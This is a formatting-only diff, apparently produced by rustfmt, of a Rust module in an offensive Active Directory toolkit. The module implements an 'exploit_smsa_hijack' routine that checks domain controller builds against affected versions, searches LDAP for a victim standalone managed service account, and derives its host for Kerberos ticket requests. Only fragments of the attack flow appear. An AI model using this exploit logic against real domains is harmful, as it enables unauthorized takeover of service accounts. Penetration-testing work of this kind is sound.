@@ -33,8 +33,8 @@
 use super::dc_version::{
     BuildVerdict, DcBuildProbe, DcCreds, probe_dc_build, verdict_from_build_only,
 };
-use overthrone_core::error::{OverthroneError, Result};
 use kerberos_asn1::Asn1Object;
+use overthrone_core::error::{OverthroneError, Result};
 use overthrone_core::proto::kerberos::{request_service_ticket, request_tgt};
 use overthrone_core::proto::ldap::LdapSession;
 use serde::{Deserialize, Serialize};
@@ -151,8 +151,7 @@ fn random_computer_name(prefix: &str) -> String {
 }
 
 fn random_password() -> String {
-    const CHARSET: &[u8] =
-        b"ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz23456789!@#$%^&*";
+    const CHARSET: &[u8] = b"ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz23456789!@#$%^&*";
     (0..24)
         .map(|_| {
             let idx = (rand::random::<u32>() as usize) % CHARSET.len();
@@ -199,7 +198,9 @@ pub async fn exploit_smsa_hijack(config: &SmsaHijackConfig) -> Result<SmsaHijack
     .await;
     let verdict = verdict_from_build_only(probe.build, AFFECTED_BUILDS);
     log.push(format!("  DC build: {}", probe.summary()));
-    log.push(format!("  Build verdict: {verdict} (UBR not visible over SRVSVC)"));
+    log.push(format!(
+        "  Build verdict: {verdict} (UBR not visible over SRVSVC)"
+    ));
     log.push(format!("  Fixed builds: {}", fixed_build_summary()));
 
     let mut ldap = if config.use_hash {
@@ -257,7 +258,8 @@ pub async fn exploit_smsa_hijack(config: &SmsaHijackConfig) -> Result<SmsaHijack
     let selected = entries.iter().find(|entry| {
         config.victim_smsa.as_deref().is_none_or(|wanted| {
             attr_values(entry, "sAMAccountName").iter().any(|s| {
-                s.eq_ignore_ascii_case(wanted) || s.trim_end_matches('$').eq_ignore_ascii_case(wanted)
+                s.eq_ignore_ascii_case(wanted)
+                    || s.trim_end_matches('$').eq_ignore_ascii_case(wanted)
             })
         })
     });
@@ -286,13 +288,18 @@ pub async fn exploit_smsa_hijack(config: &SmsaHijackConfig) -> Result<SmsaHijack
         .unwrap_or_else(|| victim_dn.clone());
     let spns = attr_values(victim, "servicePrincipalName");
     let victim_spn = spns.first().cloned();
-    let victim_host = config
-        .victim_host
-        .clone()
-        .or_else(|| victim_spn.as_deref().and_then(host_from_spn).map(String::from));
+    let victim_host = config.victim_host.clone().or_else(|| {
+        victim_spn
+            .as_deref()
+            .and_then(host_from_spn)
+            .map(String::from)
+    });
 
     log.push(format!("  Victim sMSA: {victim_sam} ({victim_dn})"));
-    log.push(format!("  Victim SPN: {}", victim_spn.as_deref().unwrap_or("(none)")));
+    log.push(format!(
+        "  Victim SPN: {}",
+        victim_spn.as_deref().unwrap_or("(none)")
+    ));
 
     let Some(victim_host) = victim_host else {
         log.push("  Could not derive victim host from SPN; pass --victim-host".to_string());
@@ -577,7 +584,10 @@ mod tests {
     #[test]
     fn host_from_spn_parses_service_principal_name() {
         assert_eq!(host_from_spn("HTTP/web.corp.local"), Some("web.corp.local"));
-        assert_eq!(host_from_spn("MSSQLSvc/sql01.corp.local:1433"), Some("sql01.corp.local:1433"));
+        assert_eq!(
+            host_from_spn("MSSQLSvc/sql01.corp.local:1433"),
+            Some("sql01.corp.local:1433")
+        );
         assert_eq!(host_from_spn("nohost"), None);
         assert_eq!(host_from_spn("HTTP/"), None);
     }
